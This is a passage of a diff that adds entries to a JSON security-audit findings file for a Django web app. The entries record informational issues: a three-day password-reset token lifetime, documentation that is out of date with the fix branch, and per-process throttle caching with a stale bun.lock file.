+    "verification_result": "settings.PASSWORD_RESET_TIMEOUT = 259200 seconds (Django default). Tokens are single-use (Stage 2 test).",
+    "final_status": "Not-Fixed",
+    "remaining_risk": "Longer exposure if a mailbox is compromised."
+  },
+  {
+    "id": "JAAGO-031",
+    "title": "Documentation does not match the fix branch",
+    "severity": "Info",
+    "category": "Configuration",
+    "file": "ARCHITECTURE.md:175,233; SETUP_GUIDE.md:64-65; README.md:181",
+    "endpoint": "n/a",
+    "evidence": "ARCHITECTURE.md still says student registration is AllowAny; SETUP_GUIDE.md says to copy .env.example (git-ignored, absent from the repo); README says no .env.example exists and does not mention backend/example.env, the THROTTLE_* variables or DRF_NUM_PROXIES; README has no test commands.",
+    "exploit_steps": "n/a",
+    "impact": "Operators may deploy without DRF_NUM_PROXIES or expect public student registration.",
+    "suggested_fix": "Update the docs for JAAGO-001/002/003 and example.env.",
+    "status": "Not-Fixed",
+    "original_severity": "Info",
+    "original_evidence": "Found in Stage 3 independent verification.",
+    "fix_commit": "none",
+    "verification_test": "Stage 3 documentation grep",
+    "verification_result": "ARCHITECTURE.md still says student registration is AllowAny; SETUP_GUIDE.md says to copy .env.example (git-ignored, absent from the repo); README says no .env.example exists and does not mention backend/example.env, the THROTTLE_* variables or DRF_NUM_PROXIES; README has no test commands.",
+    "final_status": "Not-Fixed",
+    "remaining_risk": "Operators may deploy without DRF_NUM_PROXIES or expect public student registration."
+  },
+  {
+    "id": "JAAGO-032",
+    "title": "Throttle counters are per process; bun.lock not updated",
+    "severity": "Info",
+    "category": "Infrastructure",
+    "file": "backend/config/settings.py (no CACHES); frontend/bun.lock",
+    "endpoint": "n/a",
+    "evidence": "No CACHES setting, so DRF uses LocMemCache per process; package-lock.json changed in 9ac0707 but bun.lock did not.",
+    "exploit_steps": "n/a",
+    "impact": "With several gunicorn workers the effective limit multiplies; a bun-based build may install old TanStack versions.",
+    "suggested_fix": "Configure a shared cache; regenerate bun.lock if bun is used.",
+    "status": "Not-Fixed",
+    "original_severity": "Info",
+    "original_evidence": "Found in Stage 3 independent verification.",
+    "fix_commit": "none",
+    "verification_test": "Code review",
+    "verification_result": "No CACHES setting, so DRF uses LocMemCache per process; package-lock.json changed in 9ac0707 but bun.lock did not.",
+    "final_status": "Not-Fixed",
+    "remaining_risk": "With several gunicorn workers the effective limit multiplies; a bun-based build may install old TanStack versions."
   }
 ]
